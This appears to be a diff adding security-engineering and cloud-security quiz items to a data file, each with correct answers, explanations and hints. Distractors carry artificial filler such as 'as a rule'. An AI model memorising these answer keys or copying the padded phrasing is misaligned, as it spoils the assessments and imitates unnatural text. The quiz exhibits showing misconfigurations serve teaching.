+    options: ["Optional guidance, although exceptions can occur","Security gates only at the end","Secure default patterns that are easy to use","Reduces the need for each team to design controls","Each team invents its own, as a general rule"],
+    correct: [2, 3], why: "Make secure easy.",
+    hint: "Easy."
+  },
+  {
+    id: 3351, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Blast Radius Design", difficulty: "EXPERT",
+    exhibit: "Design A: one account hosts all environments\nDesign B: separate account per environment and workload",
+    q: "Which TWO design choices reduce blast radius?",
+    options: ["One account for everything","Separate accounts per environment, as a rule","Flat network","Narrow roles and short-lived credentials","Shared admin keys, although exceptions can occur"],
+    correct: [1, 3], why: "Isolation limits impact.",
+    hint: "Separate."
+  },
+  {
+    id: 3352, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Post-Quantum Preparation", difficulty: "EXPERT",
+    q: "Which TWO steps help prepare for post-quantum change?",
+    options: ["Plan migration for long-lived data, in practice","Inventory where public key cryptography is used","Ignore it","Disable encryption","Wait for an attack, under typical conditions"],
+    correct: [0, 1], why: "Prepare early.",
+    hint: "Inventory."
+  },
+  {
+    id: 3353, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Security Champions (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO benefits come from a security champions programme?",
+    options: ["Replaces the security team","Spreads security knowledge in teams","Extends central team reach, as a rule","Reduces training","Eliminates risk, in most organisations"],
+    correct: [1, 2], why: "Champions help scale.",
+    hint: "Reach."
+  },
+  {
+    id: 3354, rank: 4, role: "security-engineering", type: "multiple-select", topic: "ZTA Design Principles", difficulty: "EXPERT",
+    q: "Which TWO design principles underpin a zero trust architecture?",
+    options: ["Perimeter only","Implicit trust inside the network, as a rule","Static allow lists forever","Continuous verification","Least privilege access, as a rule"],
+    correct: [3, 4], why: "Never implicit.",
+    hint: "Verify."
+  },
+  {
+    id: 3355, rank: 4, role: "security-engineering", type: "multiple-select", topic: "SPIFFE Role", difficulty: "EXPERT",
+    q: "Which TWO things does SPIFFE help with?",
+    options: ["Workload identity","Disk encryption","Spam filtering, in most cases","Patch tracking, in practice","Authentication between services"],
+    correct: [0, 4], why: "Service identity.",
+    hint: "Workload."
+  },
+  {
+    id: 3356, rank: 4, role: "security-engineering", type: "multiple-select", topic: "CNAPP Capabilities", difficulty: "EXPERT",
+    q: "Which TWO capabilities are typically combined in a CNAPP?",
+    options: ["Printing","Payroll, in most cases","Workload protection","Cloud posture assessment, as a rule","Badge issuance, as a rule"],
+    correct: [2, 3], why: "Unified cloud security.",
+    hint: "Posture."
+  },
+  {
+    id: 3357, rank: 4, role: "security-engineering", type: "multiple-select", topic: "SASE Elements", difficulty: "EXPERT",
+    q: "Which TWO components are often part of SASE?",
+    options: ["Zero trust network access","Disk defragmentation","Printer drivers, as a rule","Secure web gateway","Backup tapes, as a rule"],
+    correct: [0, 3], why: "Network and security together.",
+    hint: "Gateway."
+  },
+  {
+    id: 3358, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Passkey Advantages", difficulty: "EXPERT",
+    q: "Which TWO advantages do passkeys offer?",
+    options: ["No reusable password to steal","Remove device security, as a rule","Resistance to phishing, in most cases","Work on any site automatically","Easy to share, in practice"],
+    correct: [0, 2], why: "Origin-bound.",
+    hint: "Phishing."
+  },
+  {
+    id: 3359, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Engineering Metrics", difficulty: "EXPERT",
+    q: "Which TWO metrics suit a security engineering team?",
+    options: ["Tools purchased, although exceptions can occur","Time to remediate critical vulnerabilities","Meetings held","Lines of code written","Percentage of services using the paved road"],
+    correct: [1, 4], why: "Outcome metrics.",
+    hint: "Remediate."
+  },
+  {
+    id: 3360, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Architecture Reviews", difficulty: "EXPERT",
+    q: "Which TWO practices improve architecture security reviews?",
+    options: ["Skip documentation","Review after launch only, as a rule","Review early with threat models","Review without owners, as a rule","Record decisions and exceptions"],
+    correct: [2, 4], why: "Early and recorded.",
+    hint: "Early."
+  },
+  {
+    id: 3361, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Shared Responsibility Split", difficulty: "BEGINNER",
+    q: "Which TWO statements about the shared responsibility model are correct?",
+    options: ["Responsibilities never vary by service type, although exceptions can occur","The provider secures the underlying cloud infrastructure, as a rule","The customer has no security duties","The provider secures all customer data automatically","The customer remains responsible for its data and configuration"],
+    correct: [1, 4], why: "Duties are shared and vary by service.",
+    hint: "Both sides."
+  },
+  {
+    id: 3362, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Public Bucket Exposure", difficulty: "BEGINNER",
+    exhibit: "Bucket: hr-exports\nBlock public access: Off\nObject ACL: public-read\nRegion: eu-west-1",
+    q: "Which TWO settings in this bucket description increase exposure?",
+    options: ["The bucket is in one region","The bucket has a creation date","Objects are readable by anyone, as a rule","Block public access is off","The bucket is named hr-exports"],
+    correct: [2, 3], why: "Public access settings expose data.",
+    hint: "Public."
+  },
+  {
+    id: 3363, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Root Account Protection (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO measures protect a cloud root account?",
+    options: ["Create access keys for it, as a rule","Use it for daily administration","Enable multi-factor authentication","Share its password, as a general rule","Use it only for tasks that require it, as a rule"],
+    correct: [2, 4], why: "Root is all powerful.",
+    hint: "Protect."
+  },
+  {
+    id: 3364, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Encryption in Cloud Services", difficulty: "BEGINNER",
+    q: "Which TWO statements about encryption options in cloud services are correct?",
+    options: ["Keys can be managed by the provider or by the customer, as a rule","Many services offer encryption at rest, in most cases","Encryption removes access control needs, in most cases","Keys do not exist","Encryption is impossible in the cloud"],
+    correct: [0, 1], why: "Encryption options exist.",
+    hint: "Rest."
+  },
+  {
+    id: 3365, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Region Considerations", difficulty: "BEGINNER",
+    q: "Which TWO factors can influence the choice of cloud region?",
+    options: ["The vendor's logo, as a rule","Latency to users","Data residency requirements","The colour of the console","Employee birthdays"],
+    correct: [1, 2], why: "Region choice has legal and technical effects.",
+    hint: "Residency."
+  },
+  {
+    id: 3366, rank: 0, role: "cloud-security", type: "multiple-select", topic: "IaaS Customer Duties", difficulty: "BEGINNER",
+    q: "Which TWO tasks usually fall to the customer in IaaS?",
+    options: ["Operate the provider's power systems","Maintain the physical data centre","Replace broken hypervisor hardware","Configure network security rules, as a rule","Patch the guest operating system"],
+    correct: [3, 4], why: "Customer manages what it deploys.",
+    hint: "Guest OS."
+  },
+  {
+    id: 3367, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Resource Tagging (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO benefits come from tagging cloud resources?",
+    options: ["Support cost and data sensitivity tracking","Prevent all attacks, in most organisations","Encrypt resources, under typical conditions","Remove need for IAM, in most environments","Identify owners"],
+    correct: [0, 4], why: "Tags support governance.",
+    hint: "Owner."
+  },
+  {
+    id: 3368, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Cloud Service Models", difficulty: "BEGINNER",
+    q: "Which TWO pairings are correct?",
+    options: ["IaaS provides virtual infrastructure, as a rule","IaaS delivers finished email apps only","PaaS provides only physical servers, as a general rule","SaaS delivers complete applications","SaaS requires customers to patch the host OS"],
+    correct: [0, 3], why: "Models differ.",
+    hint: "Layers."
+  },
+  {
+    id: 3369, rank: 0, role: "cloud-security", type: "multiple-select", topic: "VPC Purpose", difficulty: "BEGINNER",
+    q: "Which TWO describe a virtual private cloud?",
+    options: ["A backup tape, although exceptions can occur","Customers control address ranges and rules, as a rule","A physical firewall appliance","An isolated network within a public cloud","A password manager, as a general rule"],
+    correct: [1, 3], why: "VPC isolates networks.",
+    hint: "Isolated."
+  },
+  {
+    id: 3370, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Service Level Agreements", difficulty: "BEGINNER",
+    q: "Which TWO things does an SLA typically describe?",
+    options: ["Remedies if targets are missed","Employee passwords, as a rule","Expected availability, as a rule","Firewall rules","Customer source code, as a rule"],
+    correct: [0, 2], why: "SLAs define service levels.",
+    hint: "Availability."
+  },
+  {
+    id: 3371, rank: 0, role: "cloud-security", type: "multiple-select", topic: "CDN Basics", difficulty: "BEGINNER",
+    q: "Which TWO benefits can a CDN provide?",
+    options: ["Code review","Disk encryption, as a rule","Some DDoS absorption","Lower latency for users","Password management"],
+    correct: [2, 3], why: "CDNs distribute content.",
+    hint: "Latency."
+  },
+  {
+    id: 3372, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Multi-Factor in Cloud Console", difficulty: "BEGINNER",
+    q: "Which TWO users should be required to use MFA in a cloud console?",
+    options: ["Administrators, although exceptions can occur","Only guests, as is common in many organisations","Only service accounts, although exceptions can occur","Nobody, in most cases and in normal conditions","Users who can change billing or security settings, as a rule"],
+    correct: [0, 4], why: "Protect privileged access.",
+    hint: "Admins."
+  },
+  {
+    id: 3373, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Cloud Provider Responsibility Items", difficulty: "BEGINNER",
+    q: "Which TWO tasks are the provider's in a SaaS model?",
+    options: ["Setting user permissions for the customer","Patching the application platform, as a rule","Training the customer's staff, in practice","Choosing customer data classification","Maintaining the infrastructure, as a rule"],
+    correct: [1, 4], why: "Provider runs the service.",
+    hint: "Platform."
+  },
+  {
+    id: 3374, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Backup Location", difficulty: "BEGINNER",
+    q: "Which TWO practices make cloud backups safer?",
+    options: ["Keep backups in the same account with admin access for everyone","Share backup keys, under typical conditions in practice","Store copies in a separate account or location","Disable versioning","Protect backup access with strong controls"],
+    correct: [2, 4], why: "Separate backups.",
+    hint: "Separate."
+  },
+  {
+    id: 3375, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Security Groups (Select Two)", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about security groups are correct?",
+    options: ["They store secrets, although exceptions can occur","They act as virtual firewalls, in most environments","They encrypt volumes","They control inbound and outbound traffic rules","They manage billing"],
+    correct: [1, 3], why: "Security groups filter.",
+    hint: "Firewall."
+  },
+  {
+    id: 3376, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Open Management Port", difficulty: "INTERMEDIATE",
+    exhibit: "Inbound rule: TCP 22 from 0.0.0.0/0 to bastion-sg",
+    q: "Which TWO observations in this rule are risks?",
+    options: ["A management port is open, as a rule","The protocol is TCP","The rule has a name, as a rule","The source is any address","The rule belongs to a group"],
+    correct: [0, 3], why: "Restrict management access.",
+    hint: "Any source."
+  },
+  {
+    id: 3377, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Access Key Practices", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices reduce access key risk?",
+    options: ["Share keys across teams","Store keys in public repositories","Keep keys forever, in practice","Never embed keys in code","Prefer temporary credentials"],
+    correct: [3, 4], why: "Short lived.",
+    hint: "Temporary."
+  },
+  {
+    id: 3378, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Audit Logging Value", difficulty: "INTERMEDIATE",
+    q: "Which TWO uses does cloud audit logging have?",
+    options: ["Detect unusual API activity, as a rule","Investigate who changed a resource","Increase bandwidth, as a rule","Encrypt data, in many situations","Replace backups"],
+    correct: [0, 1], why: "Audit trails.",
+    hint: "Who."
+  },
+  {
+    id: 3379, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Multi-Tenancy (Select Two)", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about multi-tenancy are correct?",
+    options: ["Isolation is irrelevant","Logical isolation separates tenants","Customers share underlying infrastructure, as a rule","Each customer has dedicated hardware always","Tenants can read each other's data by design"],
+    correct: [1, 2], why: "Shared but isolated.",
+    hint: "Shared."
+  },
+  {
+    id: 3380, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Snapshot Protection", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices protect snapshots?",
+    options: ["Restrict who can copy or share them","Store in the same account with no limits","Encrypt them","Share publicly, under typical conditions","Disable logging, in most environments"],
+    correct: [0, 2], why: "Snapshots hold data.",
+    hint: "Encrypt."
+  },
+  {
+    id: 3381, rank: 1, role: "cloud-security", type: "multiple-select", topic: "CSPM Purpose", difficulty: "INTERMEDIATE",
+    q: "Which TWO things does cloud security posture management do?",
+    options: ["Replace IAM, as a general rule","Compare settings to a baseline","Write application code, as a rule","Detect misconfigurations","Encrypt traffic, in practice"],
+    correct: [1, 3], why: "CSPM finds drift.",
+    hint: "Posture."
+  },
+  {
+    id: 3382, rank: 1, role: "cloud-security", type: "multiple-select", topic: "CASB Functions", difficulty: "INTERMEDIATE",
+    q: "Which TWO functions can a CASB provide?",
+    options: ["Policy enforcement for data in cloud apps","Compiler optimisation","Visibility of cloud service use, as a rule","Hardware repair, although exceptions can occur","Printer sharing"],
+    correct: [0, 2], why: "CASB brokers.",
+    hint: "Visibility."
+  },
+  {
+    id: 3383, rank: 1, role: "cloud-security", type: "multiple-select", topic: "KMS Concepts", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about a key management service are correct?",
+    options: ["Key use can be logged, in many situations","Rotation is impossible, in many situations","Logs cannot be generated, in practice","Keys are stored in plain text files","Keys can be created and rotated centrally"],
+    correct: [0, 4], why: "KMS controls keys.",
+    hint: "Central."
+  },
+  {
+    id: 3384, rank: 1, role: "cloud-security", type: "multiple-select", topic: "RBAC in Cloud", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices support cloud RBAC?",
+    options: ["Never remove access, as a rule","Grant owner to everyone","Review role assignments","Assign roles by job function","Use shared accounts"],
+    correct: [2, 3], why: "Controlled roles.",
+    hint: "Review."
+  },
+  {
+    id: 3385, rank: 1, role: "cloud-security", type: "multiple-select", topic: "DDoS Mitigation", difficulty: "INTERMEDIATE",
+    q: "Which TWO measures help mitigate DDoS?",
+    options: ["Open all ports, as a rule","Design services to scale","Use provider DDoS protection","Rely on a single instance","Disable monitoring, as a rule"],
+    correct: [1, 2], why: "Absorb and scale.",
+    hint: "Scale."
+  },
+  {
+    id: 3386, rank: 1, role: "cloud-security", type: "multiple-select", topic: "SSO Benefits", difficulty: "INTERMEDIATE",
+    q: "Which TWO benefits come from single sign-on?",
+    options: ["Central control of access","Fewer passwords for users","Removes all attacks","No need for MFA, as a rule","No logs"],
+    correct: [0, 1], why: "Central identity.",
+    hint: "Central."
+  },
+  {
+    id: 3387, rank: 1, role: "cloud-security", type: "multiple-select", topic: "DLP in Cloud", difficulty: "INTERMEDIATE",
+    q: "Which TWO are typical uses of DLP for cloud storage?",
+    options: ["Speed up uploads","Delete logs, as a rule","Replace encryption","Detect sensitive data","Block risky sharing"],
+    correct: [3, 4], why: "Protect data.",
+    hint: "Detect."
+  },
+  {
+    id: 3388, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Backup Isolation", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about backup protection are correct?",
+    options: ["Separate accounts or immutable storage limit that risk, as a rule","Same-account backups are safe from compromise, in most cases","Backups need no protection, under typical conditions in practice","A compromised account could delete backups in the same account","Deletion is impossible, under typical conditions in practice"],
+    correct: [0, 3], why: "Isolate backups.",
+    hint: "Separate."
+  },
+  {
+    id: 3389, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Misconfiguration Causes", difficulty: "ADVANCED",
+    q: "Which TWO factors often lead to cloud misconfiguration?",
+    options: ["Peer review","Manual changes without review, as a rule","Strong policy guardrails","Too little automation is impossible, as a rule","Complex settings across many services"],
+    correct: [1, 4], why: "Complexity and manual change.",
+    hint: "Complex."
+  },
+  {
+    id: 3390, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Metadata Service Protection (Select Two)", difficulty: "ADVANCED",
+    q: "Which TWO measures protect instance metadata?",
+    options: ["Allow any request to read it, in most cases","Store secrets there","Limit workload permissions, as a general rule","Disable logging, under typical conditions","Use the more protected version of the service"],
+    correct: [2, 4], why: "Protect credentials.",
+    hint: "Harden."
+  },
+  {
+    id: 3391, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Wildcard Policy Exhibit", difficulty: "ADVANCED",
+    exhibit: "{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}",
+    q: "Which TWO statements about this policy are correct?",
+    options: ["It allows all actions","It follows least privilege","It denies everything","It is limited to one bucket, as a rule","It applies to all resources"],
+    correct: [0, 4], why: "Wildcards are broad.",
+    hint: "All."
+  },
+  {
+    id: 3392, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Private Connectivity", difficulty: "ADVANCED",
+    q: "Which TWO benefits come from private endpoints?",
+    options: ["Traffic avoids the public internet","Smaller exposure of the service","Removes IAM, as a general rule","Eliminates logging, as a rule","Encrypts all data automatically, as a rule"],
+    correct: [0, 1], why: "Private paths.",
+    hint: "Private."
+  },
+  {
+    id: 3393, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Cross-Account Roles", difficulty: "ADVANCED",
+    q: "Which TWO controls apply to cross-account roles?",
+    options: ["Give full admin","Limit the permissions of the role","Disable audit, in most environments","Define who may assume the role","Allow any principal"],
+    correct: [1, 3], why: "Trust and permission limits.",
+    hint: "Who."
+  },
+  {
+    id: 3394, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Serverless Responsibilities", difficulty: "ADVANCED",
+    q: "Which TWO remain the customer's duties with serverless functions?",
+    options: ["Function permissions","Hypervisor patching","Application code security, as a rule","Physical security","Provider network hardware"],
+    correct: [0, 2], why: "Customer code and roles.",
+    hint: "Code."
+  },
+  {
+    id: 3395, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Infrastructure Drift", difficulty: "ADVANCED",
+    q: "Which TWO are consequences of infrastructure drift?",
+    options: ["Logs become unnecessary, in practice","Live resources differ from approved code","Changes may go unreviewed","Costs always fall, as a general rule","Security improves automatically, as a rule"],
+    correct: [1, 2], why: "Drift hides change.",
+    hint: "Drift."
+  },
+  {
+    id: 3396, rank: 2, role: "cloud-security", type: "multiple-select", topic: "CIEM Purpose", difficulty: "ADVANCED",
+    q: "Which TWO things does CIEM help with?",
+    options: ["Measure bandwidth, in practice","Find excessive cloud permissions","Encrypt storage","Replace firewalls","Right-size entitlements"],
+    correct: [1, 4], why: "CIEM manages entitlements.",
+    hint: "Permissions."
+  },
+  {
+    id: 3397, rank: 2, role: "cloud-security", type: "multiple-select", topic: "CWPP Role", difficulty: "ADVANCED",
+    q: "Which TWO capabilities are typical of workload protection platforms?",
+    options: ["Runtime threat detection, as a rule","Payroll processing, in practice","Email marketing, in most organisations","Vulnerability scanning of workloads","Badge printing, as a general rule"],
+    correct: [0, 3], why: "Protect workloads.",
+    hint: "Runtime."
+  },
+  {
+    id: 3398, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Service Control Policies", difficulty: "ADVANCED",
+    q: "Which TWO statements about SCPs are correct?",
+    options: ["They grant access to all users","They replace IAM, although exceptions can occur","They do not grant permissions by themselves","They apply only to one user, in most cases","They set permission guardrails across accounts"],
+    correct: [2, 4], why: "Guardrails.",
+    hint: "Guardrails."
+  },
+  {
+    id: 3399, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Identity Provider Federation", difficulty: "ADVANCED",
+    q: "Which TWO benefits come from federating cloud access to a corporate IdP?",
+    options: ["Separate passwords per account","No need for roles, in practice","No logs, in most environments","Consistent MFA enforcement, as a rule","Central joiner and leaver control"],
+    correct: [3, 4], why: "Central identity.",
+    hint: "Central."
+  },
+  {
+    id: 3400, rank: 2, role: "cloud-security", type: "multiple-select", topic: "VPN to Cloud", difficulty: "ADVANCED",
+    q: "Which TWO are good practices for VPN connectivity to the cloud?",
+    options: ["Allow all networks, in many situations","Disable monitoring, as a general rule","Restrict routes to what is needed, as a rule","Use strong encryption and authentication","Use shared keys everywhere, in practice"],
+    correct: [2, 3], why: "Limit exposure.",
+    hint: "Restrict."
+  },
+  {
+    id: 3401, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Key Policy Hygiene", difficulty: "ADVANCED",
+    q: "Which TWO practices apply to key policies?",
+    options: ["Limit who can administer keys","Disable audit","Give every user admin","Separate key users from key admins, as a rule","Share keys, under typical conditions"],
+    correct: [0, 3], why: "Separation.",
+    hint: "Admins."
+  },
+  {
+    id: 3402, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Logging Coverage", difficulty: "ADVANCED",
+    q: "Which TWO log types are valuable in cloud environments?",
+    options: ["Control-plane activity logs, as a rule","Printer queues, in practice","Network flow logs","Lighting schedules","Cafeteria menus, as a rule"],
+    correct: [0, 2], why: "Visibility.",
+    hint: "API and flow."
+  },
+  {
+    id: 3403, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Landing Zone Features", difficulty: "EXPERT",
+    q: "Which TWO features describe a landing zone?",
+    options: ["No policy, under typical conditions","Manual setup by each team, in practice","Unmanaged accounts, in most cases","Preconfigured guardrails and logging","Governed baseline for new accounts"],
+    correct: [3, 4], why: "Baseline.",
+    hint: "Baseline."
+  },
+  {
+    id: 3404, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Egress Controls", difficulty: "EXPERT",
+    q: "Which TWO outcomes come from egress filtering?",
+    options: ["Removes need for IAM, as a general rule","Limits destinations for data","Eliminates all exfiltration, as a rule","Helps detect unexpected outbound traffic","Speeds up transfers"],
+    correct: [1, 3], why: "Control outbound.",
+    hint: "Egress."
+  },
+  {
+    id: 3405, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Reducing Shadow IT", difficulty: "EXPERT",
+    q: "Which TWO approaches reduce shadow IT?",
+    options: ["Block everything silently","Punish all users, under typical conditions","Provide a quick process to request new services","Ignore it, under typical conditions in practice","Offer approved services that are easy to use"],
+    correct: [2, 4], why: "Offer alternatives.",
+    hint: "Easy."
+  },
+  {
+    id: 3406, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Customer-Managed Keys (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO things do customer-managed keys give?",
+    options: ["Elimination of provider duties, as a rule","No logging, as a general rule","More control over key lifecycle","Ability to revoke access to data","Automatic compliance"],
+    correct: [2, 3], why: "Control keys.",
+    hint: "Lifecycle."
+  },
+  {
+    id: 3407, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Account Separation", difficulty: "EXPERT",
+    exhibit: "Current: Account A holds production, test, shared admin tools and log archive\nProposal: separate accounts for production, test, tooling and logs",
+    q: "Which TWO observations in this layout reduce blast radius?",
+    options: ["One owner role is used everywhere, in most cases","Shared admin tooling is separated from workloads","Production is separated from test, in practice","All environments share one account, as a rule","Admin tools and logs sit with workloads, as a rule"],
+    correct: [1, 2], why: "Separate.",
+    hint: "Separate."
+  },
+  {
+    id: 3408, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Multi-Cloud Realities", difficulty: "EXPERT",
+    q: "Which TWO statements about multi-cloud are correct?",
+    options: ["It adds complexity and skills needs","It can reduce dependence on one provider","It removes all risk, as a general rule","It guarantees availability, as a general rule","It simplifies security, in most cases"],
+    correct: [0, 1], why: "Trade-offs.",
+    hint: "Complexity."
+  },
+  {
+    id: 3409, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Image Scanning", difficulty: "EXPERT",
+    q: "Which TWO benefits come from scanning container images in the registry?",
+    options: ["Removes need for runtime monitoring","Finds known vulnerable packages, as a rule","Encrypts images, in most organisations","Stops all attacks, as a general rule","Blocks deployment of non-compliant images"],
+    correct: [1, 4], why: "Shift left.",
+    hint: "Before deploy."
+  },
+  {
+    id: 3410, rank: 3, role: "cloud-security", type: "multiple-select", topic: "CNAPP Value", difficulty: "EXPERT",
+    q: "Which TWO benefits come from a CNAPP?",
+    options: ["Links risks across code, cloud and workloads","Removes owners","Replaces IAM, although exceptions can occur","Eliminates audit, under typical conditions","Combines several cloud security views, as a rule"],
+    correct: [0, 4], why: "Unified view.",
+    hint: "Unified."
+  },
+  {
+    id: 3411, rank: 3, role: "cloud-security", type: "multiple-select", topic: "DSPM Purpose", difficulty: "EXPERT",
+    q: "Which TWO things does data security posture management do?",
+    options: ["Discover sensitive data in cloud stores","Manage printers, in many situations","Patch operating systems, as a general rule","Assess exposure of that data","Replace backup, in most environments"],
+    correct: [0, 3], why: "Find data.",
+    hint: "Discover."
+  },
+  {
+    id: 3412, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Policy as Code in Cloud", difficulty: "EXPERT",
+    q: "Which TWO benefits come from policy as code with OPA-style tools?",
+    options: ["Hidden rules","Manual approval for everything, as a rule","No review, in many situations","Consistent enforcement, as a rule","Automated policy checks, as a rule"],
+    correct: [3, 4], why: "Automate.",
+    hint: "Automated."
+  },
+  {
+    id: 3413, rank: 3, role: "cloud-security", type: "multiple-select", topic: "CCM Use", difficulty: "EXPERT",
+    q: "Which TWO uses does the Cloud Controls Matrix have?",
+    options: ["Map controls to other standards","Assess cloud provider controls","Patch hosts","Encrypt data, as a general rule","Replace all contracts, as a rule"],
+    correct: [0, 1], why: "Framework.",
+    hint: "Assess."
+  },
+  {
+    id: 3414, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Cloud Incident Readiness", difficulty: "EXPERT",
+    q: "Which TWO preparations help respond to cloud incidents?",
+    options: ["Pre-create investigation roles with limited access","Share admin keys, under typical conditions in practice","Use root for investigations","Disable logging to save cost","Enable and retain audit logs, in many situations"],
+    correct: [0, 4], why: "Be ready.",
+    hint: "Logs."
+  },
+  {
+    id: 3415, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Tenant Isolation Checks", difficulty: "EXPERT",
+    q: "Which TWO checks help validate tenant isolation in a SaaS design?",
+    options: ["Trust client-supplied tenant IDs, in practice","Test that users cannot access other tenants' data","Use one shared admin, although exceptions can occur","Skip tests","Review authorisation on every request, as a general rule"],
+    correct: [1, 4], why: "Isolation.",
+    hint: "Test."
+  },
+  {
+    id: 3416, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Cloud Cost Anomalies", difficulty: "EXPERT",
+    q: "Which TWO insights can cost anomalies provide?",
+    options: ["Possible cryptomining abuse","Confirmation of encryption","Possible unauthorised resources","Reduced risk","Proof of compliance, as a general rule"],
+    correct: [0, 2], why: "Billing as signal.",
+    hint: "Spikes."
+  },
+  {
+    id: 3417, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Cloud Exit Planning (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO items belong in a cloud exit plan?",
+    options: ["Ignore dependencies","Rely on contract promises only","Data export approach, as a rule","Alternative provider options","Delay planning until needed"],
+    correct: [2, 3], why: "Plan exit.",
+    hint: "Export."
+  },
+  {
+    id: 3418, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Data Sovereignty", difficulty: "EXPERT",
+    q: "Which TWO factors relate to data sovereignty?",
+    options: ["Screen resolution","Government access rules, as a general rule","Laws of the country where data is stored","Network cable colour, under typical conditions","CPU model"],
+    correct: [1, 2], why: "Jurisdiction.",
+    hint: "Law."
+  },
+  {
+    id: 3419, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Preventive and Detective Guardrails", difficulty: "EXPERT",
+    q: "Preventive and Detective Guardrails: Which TWO statements are correct?",
+    options: ["Detective guardrails block actions, as a rule","Guardrails are unnecessary, in practice","Detective guardrails alert after the fact, as a rule","Preventive guardrails only alert, as a rule","Preventive guardrails stop risky actions"],
+    correct: [2, 4], why: "Both are useful.",
+    hint: "Prevent."
+  },
+  {
+    id: 3420, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Confidential Computing (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO statements about confidential computing are correct?",
+    options: ["It removes need for access control, as a rule","It complements encryption at rest and in transit, as a rule","It only protects backups, as a general rule","It protects data in use with hardware isolation","It replaces all encryption, in most environments"],
+    correct: [1, 3], why: "Data in use.",
+    hint: "Hardware."
+  },
+  {
+    id: 3421, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Zone Failure Risk", difficulty: "EXPERT",
+    exhibit: "Service: payments-api\nInstances: 3\nAvailability zones used: 1 (eu-west-1a)",
+    q: "Which TWO observations in this deployment summary show a resilience weakness?",
+    options: ["There is a single point of failure for the service","All instances run in one availability zone, as a rule","Auto-recovery is tested","A backup region exists","Instances span three zones, although exceptions can occur"],
+    correct: [0, 1], why: "Single zone risk.",
+    hint: "One zone."
+  },
+  {
+    id: 3422, rank: 4, role: "cloud-security", type: "multiple-select", topic: "FedRAMP Basics", difficulty: "EXPERT",
+    q: "Which TWO statements about FedRAMP are correct?",
+    options: ["It replaces ISO standards, under typical conditions in practice","It uses authorisation levels, under typical conditions in practice","It is a firewall product","It applies only to private homes","It standardises security assessment of cloud services for US federal use"],
+    correct: [1, 4], why: "Federal program.",
+    hint: "Federal."
+  },
+  {
+    id: 3423, rank: 4, role: "cloud-security", type: "multiple-select", topic: "STAR Programme", difficulty: "EXPERT",
+    q: "Which TWO items are associated with the CSA STAR programme?",
+    options: ["Registry of provider assessments","Network cables, in most organisations","Operating system updates","Hardware sales, in practice","Provider assurance, in most cases"],
+    correct: [0, 4], why: "Assurance.",
+    hint: "Assurance."
+  },
+  {
+    id: 3424, rank: 4, role: "cloud-security", type: "multiple-select", topic: "BYOK Benefits", difficulty: "EXPERT",
+    q: "Which TWO benefits come from bring your own key?",
+    options: ["Customer control of key material or lifecycle","Encryption is no longer needed, as a general rule","Ability to revoke provider access to data","Provider cannot be audited, as a general rule","Keys become unnecessary, as a general rule"],
+    correct: [0, 2], why: "Key control.",
+    hint: "Key."
+  },
+  {
+    id: 3425, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Provider Assurance Reports", difficulty: "EXPERT",
+    q: "Which TWO points apply when relying on a provider's assurance report?",
+    options: ["Ignore exceptions, in many situations","Check scope and period covered","Assume it covers customer configuration","Map controls to your own responsibilities, as a rule","Never read it, although exceptions can occur"],
+    correct: [1, 3], why: "Reports have limits.",
+    hint: "Scope."
+  },
+  {
